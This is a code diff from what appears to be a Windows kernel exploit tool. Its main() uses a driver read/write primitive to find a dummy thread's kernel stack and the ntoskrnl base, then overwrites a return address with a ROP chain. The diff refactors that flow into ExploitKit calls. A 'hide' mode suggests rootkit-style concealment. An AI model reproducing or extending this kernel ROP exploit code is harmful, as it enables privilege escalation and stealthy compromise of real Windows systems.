@@ -62,34 +62,8 @@ int main(int argc, char** argv) {
 
         string mode = argv[1];
         if (mode == "dummy") {
-            printf("Entering rop chain creation, spawning dummy thread.\n");
-            HANDLE getthreadHandle = createdummyThread();
-            initoffset(driver, offsets, 1); //if someone ever makes this faster make sure u add sleep (1000) here so the thread can suspend
-
-            DWORD tid = GetThreadId(getthreadHandle);
-            if (getthreadHandle == (HANDLE)-1)
-            {
-                printf("[-] Error! Couldn't create the \"dummy thread\". Error: 0x%lx\n", GetLastError());
-                return 1;
-            }
-            printf("[+] Created the \"dummy thread\"!\n");
-
-
-            UINT64 tidaddr = tidfinder(driver, tid, offsets);
-            printf("tid found: %llx\n", tidaddr);
-
-            UINT64 stackbase = stackbasefinder(driver, tidaddr, offsets);
-            printf("stack base of thread: %llx\n", stackbase);
-
-            UINT64 ntobase = offsets.NTOSKRNLbase;
-            printf("nroskrnlbase: %llx\n", ntobase);
-
-            UINT64 targetret = targetretaddress(driver, stackbase, ntobase, offsets);
-            printf("target return address to overwrite: %llx\n", targetret);
-
-            ropreturn(driver, ntobase, targetret, (UINT64)getthreadHandle, offsets);
-            ResumeThread(getthreadHandle);
-            printf("thread ended and it worked :) \n");
+            ExploitKit->InitRop();
+            ExploitKit->setuprop();
         }
 
         else if (mode == "hide" && argc == 3) {
@@ -170,7 +144,7 @@ int main(int argc, char** argv) {
         }
         else if (mode == "exit") {
             driver.CleanUp();
-            std:exit(0);
+            std::exit(0);
         }
         else if (mode == "help") {
             displayhelp();
